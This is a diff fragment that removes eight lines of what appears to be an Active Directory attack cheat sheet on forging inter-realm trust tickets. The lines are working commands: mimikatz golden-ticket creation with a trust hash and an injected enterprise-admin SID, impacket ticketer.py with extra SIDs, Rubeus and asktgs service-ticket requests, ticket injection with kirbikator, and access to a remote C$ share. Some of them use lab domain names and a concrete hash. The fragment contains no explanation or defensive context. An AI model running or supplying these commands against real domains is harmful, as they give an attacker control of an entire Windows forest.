@@ -1,8 +1,0 @@
-or find the TRUST_NAME$ machine account hash
-mimikatz(commandline) # kerberos::golden /domain:domain.local /sid:S-1-5-21... /rc4:HASH_TRUST$ /user:Administrator /service:krbtgt /target:external.com /ticket:c:\temp\trust.kirbi
-mimikatz(commandline) # kerberos::golden /domain:dollarcorp.moneycorp.local /sid:S-1-5-21-1874506631-3219952063-538504511 /sids:S-1-5-21-280534878-1496970234-700767426-519 /rc4:e4e47c8fc433c9e0f3b17ea74856ca6b /user:Administrator /service:krbtgt /target:moneycorp.local /ticket:c:\ad\tools\mcorp-ticket.kirbi
-ticketer.py -nthash <NT_HASH> -domain-sid <S-1-5-21-SID> -domain <domain.lab> -extra-sid <S-1-5-21-SID_ENTERPRISE_ADM-519> -spn <krbtgt/domain.lab> <dummy name>
-.\asktgs.exe c:\temp\trust.kirbi CIFS/machine.domain.local
-.\Rubeus.exe asktgs /ticket:c:\ad\tools\mcorp-ticket.kirbi /service:LDAP/mcorp-dc.moneycorp.local /dc:mcorp-dc.moneycorp.local /ptt
-kirbikator lsa .\ticket.kirbi
-ls \\machine.domain.local\c$
